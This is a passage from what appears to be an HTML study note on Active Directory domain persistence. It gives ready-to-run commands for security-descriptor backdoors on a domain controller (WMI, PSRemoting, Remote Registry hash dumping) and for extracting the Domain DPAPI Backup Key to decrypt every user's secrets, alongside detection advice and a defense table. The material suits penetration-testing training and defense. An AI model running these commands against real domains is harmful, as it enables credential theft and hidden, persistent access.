+<figure><img src="../images/diag-security-descriptors.png" alt="Security Descriptor backdoors – WMI, PSRemoting and Remote Registry" width="1500" height="646" loading="lazy" decoding="async"><figcaption>We change the SDDL of a remote access method on the DC in favor of an ordinary user (<code>student1</code>): <strong>WMI</strong> (the <code>root\cimv2</code> namespace + DCOM), <strong>PSRemoting</strong> (session configuration), or <strong>Remote Registry</strong> (DAMP → the DC$ hash → Silver Ticket). No group changes at all.</figcaption></figure>
+<h4 id="AD-Domain-Persistence-s55">Understanding SDDL <a class="anchor" href="#AD-Domain-Persistence-s55" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>ace_type;ace_flags;rights;object_guid;inherit_object_guid;account_sid
+EX: A;CI;CCDCLCSWRPWPRCWD;;;SID</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>A</code> = Allow, and the rights are letters (such as <code>CC</code>=Create Child, <code>DC</code>=Delete Child, <code>SW</code>=Self Write, <code>RP</code>=Read Property, <code>WP</code>=Write Property, <code>WD</code>=Write DACL). The SID at the end = who gets the permission.</p>
+<h4 id="AD-Domain-Persistence-s56">Understanding the SID <a class="anchor" href="#AD-Domain-Persistence-s56" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>S-1-5-21-&lt;DOMAIN_SID&gt;-1114
+ │ │ │                                        └── RID (1114)
+ │ │ └── Domain identifier
+ │ └── Identifier Authority (5 = NT Authority)
+ └── Revision</code></pre></div>
+<p class="k k-note"><strong>The Identifier Authority:</strong> <code>0</code>=Null, <code>1</code>=World (for example <code>S-1-1-0</code>=Everyone), <code>2</code>=Local, <code>3</code>=Creator, <code>5</code>=NT Authority.</p>
+<h4 id="AD-Domain-Persistence-s57">Remote WMI for non-admins <a class="anchor" href="#AD-Domain-Persistence-s57" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">RACE – on the DC for the user student1</bdi></span>
+Set-RemoteWMI -SamAccountName student1 -ComputerName dcorp-dc -namespace 'root\cimv2' -Verbose
+<span class="c"># <bdi dir="ltr">remove</bdi></span>
+Set-RemoteWMI -SamAccountName student1 -ComputerName dcorp-dc -namespace 'root\cimv2' -Remove -Verbose
+
+<span class="c"># <bdi dir="ltr">test</bdi></span>
+Get-WmiObject -Class win32_operatingsystem -ComputerName dcorp-dc</code></pre></div>
+<h4 id="AD-Domain-Persistence-s58">WinRM (PowerShell Remoting) for non-admins <a class="anchor" href="#AD-Domain-Persistence-s58" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Set-RemotePSRemoting -SamAccountName student1 -ComputerName dcorp-dc -Verbose
+Set-RemotePSRemoting -SamAccountName student1 -ComputerName dcorp-dc -Remove  <span class="c"> # <bdi dir="ltr">remove</bdi></span></code></pre></div>
+<p class="k k-warn">Unstable since the August 2020 patches.</p>
+<h4 id="AD-Domain-Persistence-s59">Pulling hashes remotely (Registry Backdoor – DAMP) <a class="anchor" href="#AD-Domain-Persistence-s59" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">with admin rights on the DC: plant the backdoor for student1</bdi></span>
+Add-RemoteRegBackdoor -ComputerName dcorp-dc -Trustee student1 -Verbose
+
+<span class="c"># <bdi dir="ltr">then as student1 (an ordinary user): pull the hashes at any time</bdi></span>
+Get-RemoteMachineAccountHash -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="ltr">the machine hash</bdi></span>
+Get-RemoteLocalAccountHash   -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="ltr">the local SAM hashes</bdi></span>
+Get-RemoteCachedCredential   -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="ltr">domain cached credentials</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <strong>DAMP</strong> changes the ACL on the Remote Registry service and certain keys, letting an ordinary user read the hashes (machine, SAM, cached) remotely at any time.</p>
+<p class="k k-opsec"><strong>Detection:</strong> Monitor SDDL changes on remote services and the Remote Registry service, and any read of the SAM/SECURITY hives by a non-admin account.</p>
+<h2 id="AD-Domain-Persistence-s60"><span class="num">15.</span> Domain DPAPI Backup Key <a class="anchor" href="#AD-Domain-Persistence-s60" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SharpDPAPI"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SharpDPAPI</a></p>
+<h3 id="AD-Domain-Persistence-s61">The idea <a class="anchor" href="#AD-Domain-Persistence-s61" aria-label="Link to this section">#</a></h3>
+<p>All DPAPI master keys of domain users are <strong>also</strong> encrypted with a single RSA key on the DC called the <strong>Domain DPAPI Backup Key</strong> (so a user who forgets their password can recover their data). So whoever holds that key can decrypt <strong>the DPAPI data of any user in the domain</strong>: browser passwords, cookies, certificates, saved credentials, KeePass protected with DPAPI...</p>
+<p>☠️ <strong>Why is it the strongest persistence?</strong> Microsoft itself says there is <strong>no officially supported way to change or rotate</strong> this key on the DCs, so it stays valid <strong>forever</strong>, even after krbtgt and every password has changed.</p>
+<figure><img src="../images/diag-dpapi-backupkey.png" alt="Domain DPAPI Backup Key" width="1500" height="593" loading="lazy" decoding="async"><figcaption>(1) Once, as DA: <code>SharpDPAPI backupkey</code> → a <code>.pvk</code> file → (2) later: copy the user&#39;s masterkey files + the blobs → (3) every masterkey has a copy encrypted with the backup key → (4) decrypt them → Credential Manager, Vault, browsers, certificates.</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s62">Extraction and use <a class="anchor" href="#AD-Domain-Persistence-s62" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">with DA privileges – pulls the key from the DC (through LSA RPC)</bdi></span>
+SharpDPAPI.exe backupkey /nowrap
+SharpDPAPI.exe backupkey /file:key.pvk           <span class="c"> # <bdi dir="ltr">saves it as a file</bdi></span>
+
+<span class="c"># <bdi dir="ltr">afterwards (at any time): decrypt any user's data</bdi></span>
+SharpDPAPI.exe certificates /pvk:&lt;backupkey_base64&gt;
+SharpDPAPI.exe credentials  /pvk:key.pvk
+SharpDPAPI.exe triage       /pvk:key.pvk         <span class="c"> # <bdi dir="ltr">everything on the machine</bdi></span>
+SharpChrome.exe logins      /pvk:key.pvk         <span class="c"> # <bdi dir="ltr">Chrome / Edge passwords</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>backupkey</code> gets the private key of the backup key (<code>G$BCKUPKEY_...</code>). After that, on any machine you reach (even as just local admin), you decrypt the master keys of <strong>every</strong> user who logged on to it, and use them to decrypt the blobs. Full DPAPI details are in the <strong>Windows-Local-PrivEsc</strong> note (DPAPI section).</p>
+<p class="k k-opsec"><strong>OPSEC / Detection:</strong> <span class="sig med" role="img" aria-label="Medium"></span> The extraction itself is an <code>LsaRetrievePrivateData</code> request on the DC (it can be detected with Event 4662 on the <code>BCKUPKEY</code> object if auditing is enabled). Using it afterwards is <strong>offline</strong> and leaves no trace on the DC.</p>
+<h2 id="AD-Domain-Persistence-s63">Defense &amp; Recovery <a class="anchor" href="#AD-Domain-Persistence-s63" aria-label="Link to this section">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Technique</th>
+<th>Recovery / protection</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Golden / Diamond Ticket</strong></td>
+<td>Change the <code>krbtgt</code> password <strong>twice</strong> (with a gap longer than the longest TGT lifetime). Once is not enough</td>
+</tr>
+<tr>
+<td><strong>Silver Ticket</strong></td>
+<td>Rotate service and machine account passwords, enable <strong>PAC validation</strong> and AES</td>
+</tr>
+<tr>
+<td><strong>DSRM</strong></td>
+<td>Rotate the DSRM password by hand, monitor <code>DsrmAdminLogonBehavior</code></td>
+</tr>
+<tr>
+<td><strong>Custom SSP / Skeleton Key</strong></td>
+<td><strong>RunAsPPL</strong> + <strong>Credential Guard</strong>, monitor <code>Security Packages</code> and DLL loads into LSASS</td>
+</tr>
+<tr>
+<td><strong>DCShadow / SID History</strong></td>
+<td>Monitor new DC registrations, check <code>sidHistory</code> regularly</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder</strong></td>
+<td>Reset the ACL to the default, monitor <code>adminCount=1</code></td>
+</tr>
+<tr>
+<td><strong>ACL / DCSync backdoor</strong></td>
+<td>Audit replication rights on the domain root, MDI for DCSync</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>Monitor <code>msDS-KeyCredentialLink</code> (Event 5136), keep Key Admins membership small</td>
+</tr>
+<tr>
+<td><strong>Golden Certificate</strong></td>
+<td>Protect the CA private key (HSM), monitor exports, renew the CA if it leaks</td>
+</tr>
+<tr>
+<td><strong>Golden gMSA</strong></td>
+<td>Protect the KDS root key as tier-0, monitor reads of it</td>
+</tr>
+<tr>
+<td><strong>DPAPI Backup Key</strong></td>
+<td>No official rotation → prevent DA access in the first place (tiering), and monitor reads of <code>BCKUPKEY</code> (Event 4662)</td>
+</tr>
+<tr>
+<td><strong>Registry / WMI backdoors</strong></td>
+<td>Audit the SDDL of remote services and the Remote Registry service</td>
+</tr>
+</tbody></table></div>
+<blockquote>
+<p>☠️ <strong>Important note:</strong> after a full domain compromise, the <strong>only guaranteed</strong> way to get rid of all persistence is rebuilding the forest (or at least rotating <strong>every</strong> secret: krbtgt twice, service accounts, DSRM, the CA key, the KDS root key, and checking all ACLs, sidHistory and KeyCredentialLink). The DPAPI Domain Backup Keys in particular <strong>cannot be changed</strong>.</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s64">References <a class="anchor" href="#AD-Domain-Persistence-s64" aria-label="Link to this section">#</a></h2>
+<ul>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/forged-tickets">The Hacker Recipes – Forged Tickets (golden / silver / diamond)</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html">HackTricks – Active Directory Methodology (Persistence)</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/security-descriptors.html">HackTricks – Security Descriptors</a></li>
+<li><a href="https://www.semperis.com/blog/golden-gmsa-attack/">Semperis – Golden gMSA Attack</a></li>
+<li><a href="https://www.hackingarticles.in/domain-persistence-golden-certificate-attack/">Hacking Articles – Domain Persistence: Golden Certificate</a></li>
+<li><a href="https://attack.mitre.org/techniques/T1649/">MITRE ATT&amp;CK T1649 – Steal or Forge Authentication Certificates</a></li>
+<li><a href="https://adsecurity.org/?p=1906">adsecurity.org – Sneaky AD Persistence (AdminSDHolder)</a></li>
+<li><a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/how-to-abuse-and-backdoor-adminsdholder-to-obtain-domain-admin-persistence">ired.team – Abuse AdminSDHolder for Domain Admin Persistence</a></li>
+<li><a href="https://github.com/jwardsmith/Active-Directory-Exploitation#rights-abuse-persistence-using-acls">GitHub – jwardsmith/Active-Directory-Exploitation (Rights Abuse)</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><a rel="prev" href="AD-Kerberos-Delegation.html"><span>Previous</span><b dir="ltr">Kerberos Delegation</b></a><a rel="next" href="AD-Trusts-Cross-Forest.html"><span>Next</span><b dir="ltr">Trusts and Cross-Forest</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
